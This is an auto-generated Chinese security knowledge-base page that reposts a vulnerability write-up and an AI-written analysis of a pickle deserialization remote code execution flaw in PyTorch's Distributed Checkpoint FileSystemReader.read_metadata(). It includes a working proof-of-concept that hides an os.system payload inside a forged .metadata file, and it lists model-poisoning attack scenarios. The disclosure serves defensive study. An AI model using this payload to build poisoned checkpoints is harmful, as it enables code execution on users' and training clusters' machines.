@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PyTorch 分布式检查点远程代码执行漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>PyTorch 分布式检查点远程代码执行漏洞分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：PyTorch Distributed Checkpoint 远程代码执行漏洞分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-13
+ · 作者：1341025112991831 · <a href="https://xz.aliyun.com/news/91159" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：
+PyTorch 是当前最主流的深度学习框架，其 Distributed Checkpoint（分布式检查点）模块被广泛用于大规模分布式训练的状态保存与恢复。该模块中 FileSystemReader 类的 read_metadata() 方法在读取检查点元数据文件（.metadata）时使用了不安全的 pickle.load() 反序列化，且未对数据来源做任何验证。攻击者可构造包含恶意 pickle 数据的检查点文件，诱使受害者加载后在其主机上自动执行任意代码，实现远程代码执行（RCE）。该漏洞本质上是针对 AI/ML 训练供应链（模型仓库、训练流程、MLOps 平台）的攻击入口，属于针对 AI 基础设施与模型供应链的攻击。
+
+- 时间线：
+1. 漏洞存在于 PyTorch 最新版本中（文章环境搭建部分明确指出直接使用最新版本即可复现）；
+2. 2026-01-13 文章发布，公开披露漏洞细节、漏洞点源码位置（torch/distributed/checkpoint/filesystem.py 约第 930 行）及完整 PoC。
+
+- 攻击原理：
+1. Python pickle 模块在反序列化时会自动调用对象的 __reduce__() 方法重建对象，若 __reduce__ 返回 (os.system, (&#39;恶意命令&#39;,))，则 pickle.load() 执行时即触发系统命令执行；
+2. 漏洞点位于 FileSystemReader.read_metadata() 中的 metadata = pickle.load(metadata_file)，直接反序列化用户可控路径下的 .metadata 文件；
+3. 攻击者构造模拟 PyTorch Metadata 结构的恶意对象（包含 state_dict_metadata、planner_data、storage_data、storage_meta、version 等期望字段），并将恶意负载嵌入 state_dict_metadata 字典中——直接 pickle.dump 恶意负载会因反序列化后类型不匹配报错，因此需伪装成合法 Metadata 结构以通过 read_metadata 的对象结构期望；
+4. 受害者调用 FileSystemReader(path).read_metadata() 时，pickle.load 反序列化恶意数据，自动触发 __reduce__ 中的任意代码执行。
+
+- 攻击详情：
+1. 漏洞特征：无输入验证（未验证 .metadata 文件来源）、无类白名单（允许反序列化任意 Python 类）、加载检查点时自动触发、path 参数完全由用户控制；
+2. PoC 通过 os.system 创建 /tmp/pytorch_pwned 文件验证代码执行成功，实际攻击场景可执行反弹 shell、数据窃取等；
+3. 值得注意的是，同一类的 read_data() 方法在加载张量时使用了 torch.load(weights_only=True) 的安全模式，而 read_metadata() 的元数据加载却未采用任何安全反序列化措施，形成明显的安全短板；
+4. 三类典型攻击场景：① HuggingFace 模型投毒——攻击者上传含恶意 .metadata 的模型仓库，受害者 snapshot_download 下载后用 FileSystemReader 加载即中招，属于 AI 模型供应链投毒；② 训练脚本 CLI 注入——训练脚本通过 --resume-from 参数接收检查点路径，攻击者控制该输入指向恶意检查点；③ MLOps 平台上传——平台后端接收用户上传的检查点并调用 read_metadata 解析，导致服务端 RCE。
+
+- 攻击特征：
+1. 漏洞类型为不受信任数据反序列化（CWE-502）导致的任意代码执行；
+2. 攻击面向 AI/ML 生态供应链：模型仓库（HuggingFace）、分布式训练流程、MLOps 平台，攻击面覆盖模型分发、训练恢复、平台服务等多个环节；
+3. 属于&#39;诱使加载&#39;型攻击，需受害者主动加载攻击者构造的检查点文件，结合模型分享生态极易实现大规模传播；
+4. 恶意负载藏于元数据文件（.metadata）而非模型权重文件中，隐蔽性较强；
+5. 影响范围为所有使用 PyTorch Distributed Checkpoint 且加载不可信来源检查点的用户、训练集群与 MLOps 平台，可进一步导致训练集群沦陷、模型与数据窃取等严重后果。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:43:10</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>PyTorch Distributed Checkpoint 远程代码执行漏洞分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">PyTorch Distributed Checkpoint 远程代码执行漏洞分析
+漏洞描述
+PyTorch 的分布式检查点模块中的 FileSystemReader 类在 read_metadata() 方法中使用不安全的 pickle.load() 函数反序列化检查点元数据文件，且未对数据来源进行任何验证。攻击者可以通过构造包含恶意 pickle 数据的检查点文件，当受害者使用 FileSystemReader 加载该检查点时，恶意代码将在反序列化过程中自动执行，从而实现任意代码执行。
+环境搭建
+直接最新的版本就可以
+漏洞复现
+PoC 代码
+#!/usr/bin/env python3
+&#34;&#34;&#34;
+PyTorch Distributed Checkpoint RCE PoC
+========================================
+
+Vulnerability: Arbitrary code execution via pickle.load()
+Location: torch/distributed/checkpoint/filesystem.py:930
+&#34;&#34;&#34;
+
+import os
+import pickle
+import tempfile
+import shutil
+from pathlib import Path
+
+
+class MaliciousPayload:
+    &#34;&#34;&#34;恶意负载 - 在反序列化时执行任意代码&#34;&#34;&#34;
+
+    def __reduce__(self):
+        # PoC: 创建文件证明代码执行
+        # 实际攻击: 可执行 reverse shell, 数据窃取等
+        return (os.system, (
+            &#39;touch /tmp/pytorch_pwned &amp;&amp; &#39;
+            &#39;echo &#34;先知社区yyds&#34; &gt; /tmp/pytorch_pwned&#39;
+        ,))
+
+
+class MaliciousMetadata:
+    &#34;&#34;&#34;模拟 PyTorch Metadata 结构，嵌入恶意负载&#34;&#34;&#34;
+
+    def __init__(self):
+        self.state_dict_metadata = {}
+        self.planner_data = None
+        self.storage_data = None
+        self.storage_meta = None
+        self.version = &#34;1.0.0&#34;
+        # 嵌入恶意负载
+        self.state_dict_metadata[&#39;malicious&#39;] = MaliciousPayload()
+
+
+def create_malicious_checkpoint():
+    &#34;&#34;&#34;创建恶意检查点目录&#34;&#34;&#34;
+    checkpoint_dir = tempfile.mkdtemp(prefix=&#34;pytorch_malicious_&#34;)
+    metadata_path = Path(checkpoint_dir) / &#34;.metadata&#34;
+
+    # 序列化恶意 Metadata 对象
+    with open(metadata_path, &#39;wb&#39;) as f:
+        pickle.dump(MaliciousMetadata(), f)
+
+    print(f&#34;[+] 恶意检查点已创建: {checkpoint_dir}&#34;)
+    return checkpoint_dir
+
+
+def exploit():
+    &#34;&#34;&#34;触发漏洞&#34;&#34;&#34;
+    checkpoint_dir = create_malicious_checkpoint()
+
+    try:
+        import torch.distributed.checkpoint as dist_cp
+
+        # 创建 FileSystemReader 并加载元数据
+        storage_reader = dist_cp.FileSystemReader(checkpoint_dir)
+        metadata = storage_reader.read_metadata()  # 触发漏洞！
+
+        # 验证代码执行
+        if os.path.exists(&#39;/tmp/pytorch_pwned&#39;):
+            print(&#34;[+] 漏洞复现成功！代码已执行！&#34;)
+            with open(&#39;/tmp/pytorch_pwned&#39;, &#39;r&#39;) as f:
+                print(f&#34;[+] 执行结果: {f.read()}&#34;)
+            return True
+
+    finally:
+        shutil.rmtree(checkpoint_dir)
+
+    return False
+
+
+if __name__ == &#34;__main__&#34;:
+    print(&#34;=&#34; * 60)
+    print(&#34;PyTorch Distributed Checkpoint RCE PoC&#34;)
+    print(&#34;=&#34; * 60)
+    exploit()
+为什么需要 MaliciousMetadata 对象呢？
+class MaliciousMetadata:
+def __init__(self):
+    self.state_dict_metadata = {}    # PyTorch Metadata 期望的字段
+    self.planner_data = None
+    self.storage_data = None
+    self.storage_meta = None
+    self.version = &#34;1.0.0&#34;
+    # 把恶意对象塞进去
+    self.state_dict_metadata[&#39;malicious&#39;] = MaliciousPayload()
+因为 read_metadata() 期望反序列化后得到一个 Metadata 对象
+如果直接 pickle.dump(MaliciousPayload())，反序列化时会报错
+所以构造一个Metadata 的对象，把恶意负载嵌进去
+漏洞分析
+漏洞原理并不难，就是根据漏洞点去构造触发文件
+FileSystemReader，漏洞点
+文件位置:
+torch/distributed/checkpoint/filesystem.py
+这个类也是会读取 read_metadata，metadata，并反序列化处理
+# 文件位置: torch/distributed/checkpoint/filesystem.py
+# 行号: 837-962
+
+class FileSystemReader(Storage
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
